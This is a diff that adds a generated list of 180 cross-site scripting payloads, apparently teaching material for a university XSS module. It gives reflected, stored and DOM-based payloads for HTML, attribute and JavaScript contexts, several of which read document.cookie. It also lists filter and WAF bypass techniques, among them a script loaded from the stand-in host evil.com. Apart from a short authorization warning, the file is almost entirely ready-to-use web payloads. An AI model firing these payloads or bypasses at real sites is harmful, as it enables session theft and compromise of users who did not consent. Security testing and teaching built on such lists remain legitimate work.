@@ -1,0 +1,305 @@
+================================================================================
+XSS PAYLOAD TEMPLATES - EDUCATIONAL USE ONLY
+Air University - XSS Module
+================================================================================
+
+⚠️  WARNING: These are educational templates only!
+⚠️  Only use on systems you own or have written authorization to test.
+⚠️  Unauthorized use is ILLEGAL.
+
+================================================================================
+
+
+================================================================================
+REFLECTED XSS
+Description: Reflected XSS - Payload in URL/request, immediately reflected in response
+================================================================================
+
+
+--- HTML CONTEXT ---
+Total Payloads: 20
+
+  1. <script>alert('XSS')</script>
+  2. <script>alert(document.cookie)</script>
+  3. <script>alert(document.domain)</script>
+  4. <script>alert(window.origin)</script>
+  5. <img src=x onerror=alert('XSS')>
+  6. <img src=x onerror=alert(document.cookie)>
+  7. <img src=javascript:alert('XSS')>
+  8. <svg/onload=alert('XSS')>
+  9. <svg><script>alert('XSS')</script></svg>
+ 10. <svg><animate onbegin=alert('XSS') attributeName=x dur=1s>
+ 11. <body onload=alert('XSS')>
+ 12. <body onpageshow=alert('XSS')>
+ 13. <iframe src=javascript:alert('XSS')>
+ 14. <iframe onload=alert('XSS')>
+ 15. <input onfocus=alert('XSS') autofocus>
+ 16. <input onblur=alert('XSS') autofocus>
+ 17. <details open ontoggle=alert('XSS')>
+ 18. <details><summary>Click</summary><script>alert('XSS')</script></details>
+ 19. <video src=x onerror=alert('XSS')>
+ 20. <audio src=x onerror=alert('XSS')>
+
+
+--- ATTRIBUTE CONTEXT ---
+Total Payloads: 15
+
+  1. " onmouseover="alert('XSS')"
+  2. " onfocus="alert('XSS')" autofocus="
+  3. " onclick="alert('XSS')"
+  4. " onerror="alert('XSS')"
+  5. ' onmouseover='alert("XSS")'
+  6. ' onfocus='alert("XSS")' autofocus='
+  7. ' onclick='alert("XSS")'
+  8. ' onerror='alert("XSS")'
+  9.  onmouseover=alert('XSS') 
+ 10.  onfocus=alert('XSS') autofocus 
+ 11.  onclick=alert(1) x=
+ 12. "><script>alert('XSS')</script>
+ 13. '><script>alert('XSS')</script>
+ 14. "><img src=x onerror=alert('XSS')>
+ 15. " style="animation-name:xss" onanimationstart="alert('XSS')"
+
+
+--- JAVASCRIPT CONTEXT ---
+Total Payloads: 17
+
+  1. </script><script>alert('XSS')</script>
+  2. </script><img src=x onerror=alert('XSS')>
+  3. </script><svg/onload=alert('XSS')>
+  4. '; alert('XSS'); //
+  5. "; alert('XSS'); //
+  6. '; alert(document.cookie); //
+  7. "; alert(document.cookie); //
+  8. ${alert('XSS')}
+  9. ${alert(document.cookie)}
+ 10. `; alert('XSS'); //
+ 11. //'; alert('XSS'); //
+ 12. /*'; alert('XSS'); //*/
+ 13. <!--'; alert('XSS'); //-->
+ 14. ';var a=1;alert('XSS');//
+ 15. ";var a=1;alert('XSS');//
+ 16. 1;alert('XSS')
+ 17. 1);alert('XSS');//
+
+
+================================================================================
+STORED XSS
+Description: Stored XSS - Payload saved in database, executed when page loads
+================================================================================
+
+
+--- HTML CONTEXT ---
+Total Payloads: 20
+
+  1. <script>alert('XSS')</script>
+  2. <script>alert(document.cookie)</script>
+  3. <script>alert(document.domain)</script>
+  4. <script>alert(window.origin)</script>
+  5. <img src=x onerror=alert('XSS')>
+  6. <img src=x onerror=alert(document.cookie)>
+  7. <img src=javascript:alert('XSS')>
+  8. <svg/onload=alert('XSS')>
+  9. <svg><script>alert('XSS')</script></svg>
+ 10. <svg><animate onbegin=alert('XSS') attributeName=x dur=1s>
+ 11. <body onload=alert('XSS')>
+ 12. <body onpageshow=alert('XSS')>
+ 13. <iframe src=javascript:alert('XSS')>
+ 14. <iframe onload=alert('XSS')>
+ 15. <input onfocus=alert('XSS') autofocus>
+ 16. <input onblur=alert('XSS') autofocus>
+ 17. <details open ontoggle=alert('XSS')>
+ 18. <details><summary>Click</summary><script>alert('XSS')</script></details>
+ 19. <video src=x onerror=alert('XSS')>
+ 20. <audio src=x onerror=alert('XSS')>
+
+
+--- ATTRIBUTE CONTEXT ---
+Total Payloads: 15
+
+  1. " onmouseover="alert('XSS')"
+  2. " onfocus="alert('XSS')" autofocus="
+  3. " onclick="alert('XSS')"
+  4. " onerror="alert('XSS')"
+  5. ' onmouseover='alert("XSS")'
+  6. ' onfocus='alert("XSS")' autofocus='
+  7. ' onclick='alert("XSS")'
+  8. ' onerror='alert("XSS")'
+  9.  onmouseover=alert('XSS') 
+ 10.  onfocus=alert('XSS') autofocus 
+ 11.  onclick=alert(1) x=
+ 12. "><script>alert('XSS')</script>
+ 13. '><script>alert('XSS')</script>
+ 14. "><img src=x onerror=alert('XSS')>
+ 15. " style="animation-name:xss" onanimationstart="alert('XSS')"
+
+
+--- JAVASCRIPT CONTEXT ---
+Total Payloads: 17
+
+  1. </script><script>alert('XSS')</script>
+  2. </script><img src=x onerror=alert('XSS')>
+  3. </script><svg/onload=alert('XSS')>
+  4. '; alert('XSS'); //
+  5. "; alert('XSS'); //
+  6. '; alert(document.cookie); //
+  7. "; alert(document.cookie); //
+  8. ${alert('XSS')}
+  9. ${alert(document.cookie)}
+ 10. `; alert('XSS'); //
+ 11. //'; alert('XSS'); //
+ 12. /*'; alert('XSS'); //*/
+ 13. <!--'; alert('XSS'); //-->
+ 14. ';var a=1;alert('XSS');//
+ 15. ";var a=1;alert('XSS');//
+ 16. 1;alert('XSS')
+ 17. 1);alert('XSS');//
+
+
+================================================================================
+DOM BASED XSS
+Description: DOM-based XSS - Client-side JavaScript processes user input unsafely
+================================================================================
+
+
+--- JAVASCRIPT CONTEXT ---
+Total Payloads: 17
+
+  1. </script><script>alert('XSS')</script>
+  2. </script><img src=x onerror=alert('XSS')>
+  3. </script><svg/onload=alert('XSS')>
+  4. '; alert('XSS'); //
+  5. "; alert('XSS'); //
+  6. '; alert(document.cookie); //
+  7. "; alert(document.cookie); //
+  8. ${alert('XSS')}
+  9. ${alert(document.cookie)}
+ 10. `; alert('XSS'); //
+ 11. //'; alert('XSS'); //
+ 12. /*'; alert('XSS'); //*/
+ 13. <!--'; alert('XSS'); //-->
+ 14. ';var a=1;alert('XSS');//
+ 15. ";var a=1;alert('XSS');//
+ 16. 1;alert('XSS')
+ 17. 1);alert('XSS');//
+
+
+--- HTML CONTEXT ---
+Total Payloads: 20
+
+  1. <script>alert('XSS')</script>
+  2. <script>alert(document.cookie)</script>
+  3. <script>alert(document.domain)</script>
+  4. <script>alert(window.origin)</script>
+  5. <img src=x onerror=alert('XSS')>
+  6. <img src=x onerror=alert(document.cookie)>
+  7. <img src=javascript:alert('XSS')>
+  8. <svg/onload=alert('XSS')>
+  9. <svg><script>alert('XSS')</script></svg>
+ 10. <svg><animate onbegin=alert('XSS') attributeName=x dur=1s>
+ 11. <body onload=alert('XSS')>
+ 12. <body onpageshow=alert('XSS')>
+ 13. <iframe src=javascript:alert('XSS')>
+ 14. <iframe onload=alert('XSS')>
+ 15. <input onfocus=alert('XSS') autofocus>
+ 16. <input onblur=alert('XSS') autofocus>
+ 17. <details open ontoggle=alert('XSS')>
+ 18. <details><summary>Click</summary><script>alert('XSS')</script></details>
+ 19. <video src=x onerror=alert('XSS')>
+ 20. <audio src=x onerror=alert('XSS')>
+
+
+
+================================================================================
+BYPASS TECHNIQUES
+These demonstrate how attackers evade filters and WAFs
+================================================================================
+
+
+--- CASE MANIPULATION ---
+Total Payloads: 5
+
+  1. <ScRiPt>alert('XSS')</ScRiPt>
+  2. <sCrIpT>alert('XSS')</sCrIpT>
+  3. <IMG SRC=x ONERROR=alert('XSS')>
+  4. <SvG/OnLoAd=alert('XSS')>
+  5. <BODY ONLOAD=alert('XSS')>
+
+
+--- ENCODING ---
+Total Payloads: 6
+
+  1. &#60;script&#62;alert('XSS')&#60;/script&#62;
+  2. &#x3C;script&#x3E;alert('XSS')&#x3C;/script&#x3E;
+  3. %3Cscript%3Ealert('XSS')%3C/script%3E
+  4. %3Cimg%20src%3Dx%20onerror%3Dalert('XSS')%3E
+  5. \u003cscript\u003ealert('XSS')\u003c/script\u003e
+  6. \x3cscript\x3ealert('XSS')\x3c/script\x3e
+
+
+--- TAG SWITCHING ---
+Total Payloads: 8
+
+  1. <marquee onstart=alert('XSS')>
+  2. <select onfocus=alert('XSS') autofocus>
+  3. <textarea onfocus=alert('XSS') autofocus>
+  4. <keygen onfocus=alert('XSS') autofocus>
+  5. <object data=javascript:alert('XSS')>
+  6. <embed src=javascript:alert('XSS')>
+  7. <<script>alert('XSS')//<</script>
+  8. <script>alert('XSS')<!--
+
+
+--- WHITESPACE ABUSE ---
+Total Payloads: 6
+
+  1. <img/src=x/onerror=alert('XSS')>
+  2. <img	src=x	onerror=alert('XSS')>
+  3. <img
+src=x
+onerror=alert('XSS')>
+  4. <img
+src=x
+onerror=alert('XSS')>
+  5. <svg/onload=alert('XSS')>
+  6. <svg
+onload=alert('XSS')>
+
+
+--- NULL BYTE ---
+Total Payloads: 3
+
+  1. <script>alert('XSS')%00</script>
+  2. <img src=x%00onerror=alert('XSS')>
+  3. <svg/onload=alert('XSS')%00>
+
+
+--- FILTER EVASION ---
+Total Payloads: 6
+
+  1. <scr<!--comment-->ipt>alert('XSS')</scr<!--comment-->ipt>
+  2. <img sr<!--comment-->c=x one<!--comment-->rror=alert('XSS')>
+  3. &#x3C;&#x73;&#x63;&#x72;&#x69;&#x70;&#x74;&#x3E;alert('XSS')
+  4. <ScR%69pT>alert('XSS')</sCr%69pT>
+  5. <scr<script>ipt>alert('XSS')</scr</script>ipt>
+  6. <script/src=//evil.com/xss.js>
+
+
+--- CONTEXT BREAKING ---
+Total Payloads: 5
+
+  1. "><script>alert('XSS')</script><"
+  2. '><script>alert('XSS')</script><'
+  3. </title><script>alert('XSS')</script>
+  4. </textarea><script>alert('XSS')</script>
+  5. </style><script>alert('XSS')</script>
+
+
+================================================================================
+METADATA
+================================================================================
+Generated: 2026-02-17T13:51:43.966316
+Version: 1.0.0
+Total Payloads: 180
+
+================================================================================
